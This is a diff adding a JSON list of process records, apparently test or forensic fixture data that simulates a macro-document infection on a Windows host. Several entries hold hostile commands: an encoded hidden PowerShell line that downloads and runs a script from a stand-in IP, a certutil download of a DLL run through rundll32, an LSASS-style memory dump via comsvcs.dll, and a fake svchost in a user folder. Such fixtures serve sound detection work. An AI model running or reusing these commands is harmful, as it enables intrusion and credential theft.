@@ -1,0 +1,42 @@
+[
+  {
+    "PID": 4120,
+    "Process": "WINWORD.EXE",
+    "Args": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\jdoe\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\Q4_Invoice.docm\""
+  },
+  {
+    "PID": 4388,
+    "Process": "powershell.exe",
+    "Args": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA0ADUALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA="
+  },
+  {
+    "PID": 4560,
+    "Process": "certutil.exe",
+    "Args": "certutil.exe -urlcache -split -f http://203.0.113.45/msupd.dll C:\\Users\\jdoe\\AppData\\Local\\Temp\\msupd.dll"
+  },
+  {
+    "PID": 4700,
+    "Process": "rundll32.exe",
+    "Args": "rundll32.exe C:\\Users\\jdoe\\AppData\\Local\\Temp\\msupd.dll,Start"
+  },
+  {
+    "PID": 4512,
+    "Process": "rundll32.exe",
+    "Args": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 652 C:\\Users\\Public\\l.dmp full"
+  },
+  {
+    "PID": 4620,
+    "Process": "svchost.exe",
+    "Args": "C:\\Users\\jdoe\\AppData\\Roaming\\svchost.exe -k netsvc"
+  },
+  {
+    "PID": 780,
+    "Process": "svchost.exe",
+    "Args": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch"
+  },
+  {
+    "PID": 3020,
+    "Process": "chrome.exe",
+    "Args": "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\""
+  }
+]
